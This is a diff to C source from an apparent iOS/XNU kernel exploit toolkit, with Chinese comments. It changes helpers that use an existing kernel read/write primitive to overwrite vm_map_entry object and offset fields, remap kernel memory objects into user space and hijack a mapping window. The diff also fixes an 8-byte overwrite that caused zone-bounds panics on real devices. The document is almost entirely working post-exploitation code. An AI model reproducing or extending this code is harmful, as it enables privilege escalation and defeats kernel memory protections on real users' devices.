@@ -380,11 +380,11 @@ bool vm_pack_selfcheck(const vmentry_info_t *entries, int n, vm_packcheck_t *out
         }
         uint8_t b[EARLY_KRW_LENGTH];
         memset(b, 0, sizeof(b));
-        if (!vm_kread20(entries[i].entry + OFF_VM_ENTRY_OBJ_WORD, b)) {
+        if (!vm_kread20(entries[i].entry + OFF_VM_ENTRY_TAIL, b)) {
             break;
         }
         uint32_t packed = 0;
-        memcpy(&packed, b + 4, 4);   /* 0x3C: vme_object_or_delta */
+        memcpy(&packed, b + 0x0C, 4);   /* 0x3C: vme_object_or_delta */
         if (packed == 0) {
             continue;                /* __PAGEZERO 之类没有 object 的 entry */
         }
@@ -434,14 +434,14 @@ bool vm_getptr(uint64_t map, uint64_t address, vmobj_t *out) {
     uint8_t b[EARLY_KRW_LENGTH];
     memset(b, 0, sizeof(b));
     /* 0x38..0x58：ctx+packed(0x38) 与 alias+offset(0x40) */
-    if (!vm_kread20(e.entry + OFF_VM_ENTRY_OBJ_WORD, b)) {
+    if (!vm_kread20(e.entry + OFF_VM_ENTRY_TAIL, b)) {
         LOG_ERR("vmgetptr: 读 entry 对象字段失败");
         return false;
     }
     uint64_t union_word = 0;
     uint64_t off_word = 0;
-    memcpy(&union_word, b + 0x00, 8);
-    memcpy(&off_word, b + 0x08, 8);
+    memcpy(&union_word, b + ENTRY_TAIL_UNION, 8);
+    memcpy(&off_word, b + ENTRY_TAIL_OFFSET, 8);
 
     uint32_t ctx = (uint32_t)(union_word & 0xFFFFFFFFULL);
     uint32_t packed = (uint32_t)(union_word >> 32);
@@ -570,21 +570,72 @@ static void vm_object_ref_down(vmobj_t *o) {
  *   0x40 低 12 位是 alias，也必须保留；高 52 位是 vme_offset（单位：VME_OFFSET 的 <<12）
  * 用两次 8 字节 RMW 写，避免 kwrite_zone_element 整块覆盖 entry 尾部。
  */
+static bool vm_entry_read_tail(uint64_t entry, uint64_t *union_word, uint64_t *off_word, uint8_t *raw32) {
+    uint8_t b[EARLY_KRW_LENGTH];
+    memset(b, 0, sizeof(b));
+    if (!vm_kread20(entry + OFF_VM_ENTRY_TAIL, b)) {
+        return false;
+    }
+    uint64_t u = 0;
+    uint64_t o = 0;
+    memcpy(&u, b + ENTRY_TAIL_UNION, 8);
+    memcpy(&o, b + ENTRY_TAIL_OFFSET, 8);
+    if (union_word) {
+        *union_word = u;
+    }
+    if (off_word) {
+        *off_word = o;
+    }
+    if (raw32) {
+        memcpy(raw32, b, 32);
+    }
+    return true;
+}
+
+static bool vm_entry_write_tail(uint64_t entry, const uint8_t *raw32) {
+    return kwrite_length(entry + OFF_VM_ENTRY_TAIL, (void *)raw32, 32);
+}
+
+/*
+ * 只改 entry 尾部 0x38/0x40 两个 8 字节字段，整段读写固定在 0x30..0x50。
+ * 旧写法在 0x38 处写 32 字节 -> 0x58，越界 8 字节，真机直接
+ * "zone bound checks ... overflows object ... of size 80" panic。
+ */
 static bool vm_entry_write_object(uint64_t entry, uint32_t ctx, uint32_t packed,
                                   uint64_t alias, uint64_t obj_off) {
+    uint8_t b[EARLY_KRW_LENGTH];
+    uint64_t old_union = 0;
+    uint64_t old_off = 0;
+    if (!vm_entry_read_tail(entry, &old_union, &old_off, b)) {
+        LOG_ERR("entry tail 读取失败");
+        return false;
+    }
+
     uint64_t raw = (obj_off >> 12) & VM_PP_MASK52;
     uint64_t new_union = ((uint64_t)packed << 32) | (uint64_t)ctx;
     uint64_t new_off = (alias & 0xFFFULL) | (raw << 12);
 
-    if (!early_kwrite64(entry + OFF_VM_ENTRY_OBJ_WORD, new_union)) {
-        LOG_ERR("写 entry+0x38 失败");
+    memcpy(b + ENTRY_TAIL_UNION, &new_union, 8);
+    memcpy(b + ENTRY_TAIL_OFFSET, &new_off, 8);
+
+    if (!vm_entry_write_tail(entry, b)) {
+        LOG_ERR("entry tail 写入失败");
         return false;
     }
-    if (!early_kwrite64(entry + OFF_VM_ENTRY_OFFSET_WORD, new_off)) {
-        LOG_ERR("写 entry+0x40 失败");
-        return false;
-    }
+    LOG_K("  entry tail: union 0x%016llx -> 0x%016llx  off 0x%016llx -> 0x%016llx",
+          (unsigned long long)old_union, (unsigned long long)new_union,
+          (unsigned long long)old_off, (unsigned long long)new_off);
     return true;
+}
+
+static void vm_entry_restore(uint64_t entry, uint64_t union_word, uint64_t off_word) {
+    uint8_t b[EARLY_KRW_LENGTH];
+    if (!vm_entry_read_tail(entry, NULL, NULL, b)) {
+        return;
+    }
+    memcpy(b + ENTRY_TAIL_UNION, &union_word, 8);
+    memcpy(b + ENTRY_TAIL_OFFSET, &off_word, 8);
+    vm_entry_write_tail(entry, b);
 }
 
 /* ============================================================
@@ -728,13 +779,13 @@ bool vm_create_shmem_with_obj(vmobj_t *o, vmshmem_t *out) {
 
         uint8_t b[EARLY_KRW_LENGTH];
         memset(b, 0, sizeof(b));
-        if (!vm_kread20(ent + OFF_VM_ENTRY_OBJ_WORD, b)) {
+        if (!vm_kread20(ent + OFF_VM_ENTRY_TAIL, b)) {
             goto out_port;
         }
         uint64_t union_word = 0;
         uint64_t off_word = 0;
-        memcpy(&union_word, b + 0x00, 8);
-        memcpy(&off_word, b + 0x08, 8);
+        memcpy(&union_word, b + ENTRY_TAIL_UNION, 8);
+        memcpy(&off_word, b + ENTRY_TAIL_OFFSET, 8);
         uint32_t ctx = (uint32_t)(union_word & 0xFFFFFFFFULL);
         uint64_t alias = off_word & 0xFFFULL;
 
@@ -758,8 +809,7 @@ bool vm_create_shmem_with_obj(vmobj_t *o, vmshmem_t *out) {
                          FALSE, prot, prot, VM_INHERIT_NONE);
         if (kr != KERN_SUCCESS) {
             LOG_ERR("  mach_vm_map 失败: %s (%d)，回滚 entry", mach_error_string(kr), kr);
-            early_kwrite64(ent + OFF_VM_ENTRY_OBJ_WORD, old_union);
-            early_kwrite64(ent + OFF_VM_ENTRY_OFFSET_WORD, old_off);
+            vm_entry_restore(ent, old_union, old_off);
             goto out_port;
         }
 
@@ -846,13 +896,13 @@ static bool vm_hijack_self_window(vmobj_t *o, uint64_t size, vmshmem_t *out) {
 
     uint8_t b[EARLY_KRW_LENGTH];
     memset(b, 0, sizeof(b));
-    if (!vm_kread20(e.entry + OFF_VM_ENTRY_OBJ_WORD, b)) {
+    if (!vm_kread20(e.entry + OFF_VM_ENTRY_TAIL, b)) {
         return false;
     }
     uint64_t union_word = 0;
     uint64_t off_word = 0;
-    memcpy(&union_word, b + 0x00, 8);
-    memcpy(&off_word, b + 0x08, 8);
+    memcpy(&union_word, b + ENTRY_TAIL_UNION, 8);
+    memcpy(&off_word, b + ENTRY_TAIL_OFFSET, 8);
     uint32_t ctx = (uint32_t)(union_word & 0xFFFFFFFFULL);
     uint64_t alias = off_word & 0xFFFULL;
 
